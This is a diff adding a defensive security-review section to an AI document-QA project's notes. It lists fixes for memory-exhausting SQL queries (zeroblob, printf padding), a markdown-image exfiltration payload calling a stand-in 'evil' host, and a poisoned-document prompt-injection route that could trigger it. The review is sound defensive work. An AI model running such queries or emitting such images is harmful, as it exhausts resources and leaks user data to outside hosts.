@@ -1062,3 +1062,50 @@ flag including the "not on traps" rule). 375 tests pass.
 nothing about *wrong* answers. Recall is unknown: I only know that nothing else in the 149 answers contained these phrases,
 not that no other hedge exists. It measures that dh-05 type failures are now visible in the scorecard; it does not make the
 agent commit to the figure (that needs a prompt or model change and a Gemini run, not done).
+
+## 18. Security review (2026-12-24)
+
+Manual review of the tools, API, MCP server, UI, Docker/CI files and dependencies. Scope
+limits: no penetration test, no review of Streamlit/FastAPI internals, Docker never built.
+
+**Found and fixed**
+- `run_sql` memory exhaustion (real, reproduced). The 5 s time limit cannot interrupt a single
+  SQL function call, so `SELECT length(hex(zeroblob(300000000)))` allocated a 600 MB value
+  (process peak ~1 GB). Fix: `SQLITE_LIMIT_LENGTH` = 1 MB per value and `SQLITE_LIMIT_SQL_LENGTH`
+  = 10 kB. The same queries now fail with "A value in this query is too large" at ~24 MB.
+  `printf('%.*c', 200000000, 'a')` returns NULL under the limit instead of allocating.
+- `calculate` accepted non-finite numbers (`1e999` parses to infinity; `0*1e999` gave NaN).
+  Now rejected. Correctness issue more than a security one.
+- Daily quota counter: non-atomic write (a crash could leave a corrupt file, which the reader
+  treats as 0) and lost updates between threads. Now written atomically under a lock.
+- Markdown image exfiltration: model answers and PDF quotes were rendered with `st.markdown`,
+  and a markdown image such as `![](https://evil/?q=...)` is fetched by the browser by itself.
+  A poisoned document could make the model emit one. Images, reference definitions and
+  resource-loading HTML tags are now stripped (`ui/sanitize.py`). Links still render (they need
+  a click); raw HTML is not enabled. The corpus is our own nine prospectuses, so the practical
+  risk was low.
+- `docker-compose.yml` published the unauthenticated API (and the UI) on all interfaces; ports
+  are now bound to 127.0.0.1. Dockerfile pins the uv image to the local version (0.13.12).
+  Not verified: that this image tag exists (Docker is not installed here).
+
+**Checked, no problem found**
+- No `eval`/`exec`/`pickle`/`shell=True`. The two `subprocess` calls use fixed argument lists
+  (tesseract with PNG on stdin; `git rev-parse`). The calculator is an AST whitelist.
+- SQL: read-only URI + `query_only` + authorizer + single statement + SELECT/WITH check.
+- Secrets: key only in `.env`; git history and tracked files scanned (key, `AIza...`, GitHub and
+  other token patterns, private key headers): clean. No home paths or email in tracked files.
+  Informational: commit author email is the owner's public GitHub address.
+- CI: `permissions: contents: read`, no secrets used.
+
+**Known, not fixed**
+- Dependency audit (`pip-audit`, 14 findings in chromadb 1.5.9, orjson 3.13.0, pillow 13.0.0,
+  none with a fixed version published yet). My assessment, not proven: chromadb items concern
+  its HTTP server / auth provider / `trust_remote_code` API, and we use the embedded local
+  client only; orjson items need attacker-controlled memoryviews or colliding keys that we do
+  not feed it; the pillow item is `ImageMath` on a crafted TIFF, which we never call. Re-run
+  the audit when new versions appear.
+- The API has no authentication. It is meant for local use; the global 40/day cap bounds the
+  Gemini spend. Do not expose it publicly with a key configured.
+- Quota is per day across all visitors and per session; a visitor can reset the session limit
+  by reloading (known exercise from earlier).
+- GitHub Actions are pinned by tag, not commit SHA.
